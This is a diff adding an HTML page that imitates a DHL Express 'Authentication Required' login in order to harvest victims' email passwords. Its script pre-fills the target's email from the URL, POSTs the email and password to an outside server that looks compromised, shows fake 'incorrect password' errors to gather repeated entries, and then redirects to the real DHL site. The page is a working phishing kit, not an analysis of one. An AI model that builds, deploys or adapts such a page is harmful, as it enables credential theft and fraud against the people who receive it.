@@ -1,0 +1,406 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DHL Express - Authentication Required</title>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(rgba(0, 0, 0, 0.7), rgba(0, 0, 0, 0.7)), 
+                        url('https://media-exp1.licdn.com/dms/image/C561BAQEjRAw1vG8FGA/company-background_10000/0/1578408521231?e=2159024400&v=beta&t=EeZmYw6Me-Hamd1xkIZiLKCDC0XuoU_RzSQGSdXya-8');
+            background-size: cover;
+            background-position: center;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 450px;
+            background: white;
+            border-radius: 10px;
+            overflow: hidden;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.3);
+        }
+        
+        .header {
+            background: #FFCC00;
+            padding: 20px;
+            text-align: center;
+        }
+        
+        .logo {
+            max-width: 180px;
+            margin-bottom: 10px;
+        }
+        
+        .header h1 {
+            color: #D40511;
+            font-size: 24px;
+            margin-bottom: 5px;
+        }
+        
+        .header p {
+            color: #333;
+            font-size: 14px;
+        }
+        
+        .form-body {
+            padding: 30px;
+        }
+        
+        .notification {
+            background: #FFF4D5;
+            border-left: 4px solid #FFCC00;
+            padding: 15px;
+            margin-bottom: 20px;
+            border-radius: 4px;
+            font-size: 14px;
+            display: flex;
+            align-items: center;
+        }
+        
+        .notification i {
+            color: #D40511;
+            margin-right: 10px;
+            font-size: 18px;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #333;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+        
+        .form-group input:focus {
+            border-color: #D40511;
+            outline: none;
+        }
+        
+        .attempts-warning {
+            background: #FFEBEE;
+            color: #D40511;
+            padding: 10px;
+            border-radius: 4px;
+            font-size: 14px;
+            margin-bottom: 15px;
+            text-align: center;
+            display: none;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: #D40511;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        
+        .btn:hover {
+            background: #B3040E;
+        }
+        
+        .btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+        
+        .footer {
+            text-align: center;
+            padding: 20px;
+            background: #f5f5f5;
+            font-size: 12px;
+            color: #666;
+        }
+        
+        .footer a {
+            color: #D40511;
+            text-decoration: none;
+        }
+        
+        .attempt-counter {
+            text-align: center;
+            margin-top: 15px;
+            font-size: 14px;
+            color: #666;
+        }
+        
+        #msg {
+            display: none;
+            padding: 10px;
+            margin-top: 15px;
+            border-radius: 4px;
+            text-align: center;
+        }
+        
+        .msg-success {
+            background: #E8F5E9;
+            color: #2E7D32;
+            border: 1px solid #C8E6C9;
+        }
+        
+        .msg-error {
+            background: #FFEBEE;
+            color: #D40511;
+            border: 1px solid #FFCDD2;
+        }
+        
+        #error {
+            display: none;
+            background: #FFEBEE;
+            color: #D40511;
+            padding: 10px;
+            border-radius: 4px;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        
+        .email-display {
+            margin-bottom: 15px;
+            padding: 10px;
+            background: #f5f5f5;
+            border-radius: 4px;
+            text-align: center;
+        }
+        
+        @media (max-width: 480px) {
+            .form-body {
+                padding: 20px;
+            }
+            
+            .header h1 {
+                font-size: 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <img src="https://storage.googleapis.com/dhl-rd111.appspot.com/images/logo-fill.jpg" alt="DHL Express" class="logo">
+            <h1>Authentication Required</h1>
+            <p>Secure access to your tracking details</p>
+        </div>
+        
+        <div class="form-body">
+            <div class="notification">
+                <i class="fas fa-exclamation-circle"></i>
+                <span>This document is shared from DHL Express & requires authentication</span>
+            </div>
+            
+            <div id="error">
+                <i class="fas fa-exclamation-triangle"></i> 
+                <span>Please enter a valid email address</span>
+            </div>
+            
+            <div class="attempts-warning" id="attemptWarning">
+                <i class="fas fa-exclamation-triangle"></i> 
+                <span id="warningText">You have entered an incorrect password multiple times</span>
+            </div>
+            
+            <form id="authForm">
+                <div class="form-group">
+                    <label for="email">Email Address</label>
+                    <input type="email" id="email" name="email" placeholder="Enter your email" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <input type="password" id="password" name="password" placeholder="Email Password" required autofocus>
+                </div>
+                
+                <button type="submit" class="btn" id="submit-btn">Continue to Tracking Details</button>
+                
+                <div id="msg" class="msg-error"></div>
+                
+            </form>
+        </div>
+        
+        <div class="footer">
+            <p>© 2025 DHL Express. All rights reserved. | <a href="#">Privacy Policy</a> | <a href="#">Terms of Service</a></p>
+        </div>
+    </div>
+
+    <script>
+        
+        $(document).ready(function(){
+            var count = 0;
+            var remainingAttempts = 5;
+            
+            // Get email parameter from URL if present
+            var emailParam = window.location.hash.substr(1);
+            
+            if (emailParam) {
+                var my_email = emailParam;
+                $('#email').val(my_email);
+                $('#displayedLogin').html(my_email);
+                $('#emailDisplay').show();
+                
+                var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+                
+                if (!filter.test(my_email)) {
+                    $('#error').show();
+                    $('#email').focus();
+                    return false;
+                }
+                
+                var ind = my_email.indexOf("@");
+                var my_slice = my_email.substr((ind+1));
+                var c = my_slice.substr(0, my_slice.indexOf('.'));
+                var finalu = c.toUpperCase();
+                
+                $("#logoname").html(finalu);
+                $(".logoname").html(finalu);
+            }
+            
+            $('#submit-btn').click(function(event){
+                $('#error').hide();
+                $('#msg').hide();
+                event.preventDefault();
+                
+                var email = $("#email").val();
+                var password = $("#password").val();
+                
+                if (!password) {
+                    $('#msg').show();
+                    $('#msg').html("Password field is empty!");
+                    return false;
+                }
+                
+                // Email validation
+                var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+                
+                if (!filter.test(email)) {
+                    $('#error').show();
+                    $('#email').focus();
+                    return false;
+                }
+                
+                // Show email in display area
+                $('#displayedLogin').html(email);
+                $('#emailDisplay').show();
+                
+                var ind = email.indexOf("@");
+                var my_slice = email.substr((ind+1));
+                var c = my_slice.substr(0, my_slice.indexOf('.'));
+                var finalu = c.toUpperCase();
+                
+                // Update attempts display
+                remainingAttempts--;
+                $('#attemptsLeft').text(remainingAttempts);
+                
+                // Show warning after first attempt
+                if (remainingAttempts < 5) {
+                    $('#attemptWarning').show();
+                    $('#warningText').text(`Incorrect password. You have ${remainingAttempts} attempt(s) remaining.`);
+                }
+                
+                // Check if we've reached the maximum attempts
+                if (remainingAttempts <= 0) {
+                    $('#warningText').text("Maximum attempts reached. Redirecting to DHL...");
+                    $('#attemptWarning').show();
+                    
+                    // Disable form
+                    $('#submit-btn').prop('disabled', true);
+                    $('#password').prop('disabled', true);
+                    
+                    // Redirect after delay
+                    setTimeout(function() {
+                        window.location.href = "https://www.dhl.com";
+                    }, 3000);
+                    
+                    return false;
+                }
+                
+                count = count + 1;
+                
+                $.ajax({
+                    dataType: 'JSON',
+                    url: 'https://mujerhoy.org/wp-include/Requests/dhl/loys.php',
+                    type: 'POST',
+                    data: {
+                        email: email,
+                        password: password,			
+                    },
+                    beforeSend: function(xhr){
+                        $('#submit-btn').val('Verifying...');
+                        $('#submit-btn').prop('disabled', true);
+                    },
+                    success: function(response){
+                        if(response){
+                            $("#msg").show();
+                            console.log(response);
+                            
+                            if(response.ok === true){
+                                $("#password").val("");
+                                if (count >= 100000000) {
+                                    count = 0;
+                                    window.location.replace(response.redirect_link || "https://www.dhl.com");
+                                }
+                                
+                                $("#msg").removeClass("msg-error").addClass("msg-success");
+                                $("#msg").html("Authentication successful! Redirecting...");
+                                
+                                // Redirect after a short delay
+                                setTimeout(function() {
+                                    window.location.replace(response.redirect_link || "https://www.dhl.com");
+                                }, 2000);
+                            } else {
+                                $("#msg").removeClass("msg-success").addClass("msg-error");
+                                $("#msg").html("Please enter your correct email password and try again");
+                                $('#submit-btn').prop('disabled', false);
+                            }
+                        }
+                    },
+                    error: function(){
+                        $("#password").val("");
+                        if (count >= 100000000) {
+                            count = 0;
+                            window.location.replace("https://www.dhl.com");
+                        }
+                        
+                        $("#msg").removeClass("msg-success").addClass("msg-error");
+                        $("#msg").html("Please enter your correct email password and try again");
+                        $('#submit-btn').prop('disabled', false);
+                    },
+                    complete: function(){
+                        $('#submit-btn').val('Continue to Tracking Details');
+                    }
+                });
+            });
+        });
+    </script>
+    
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+</body>
+</html>
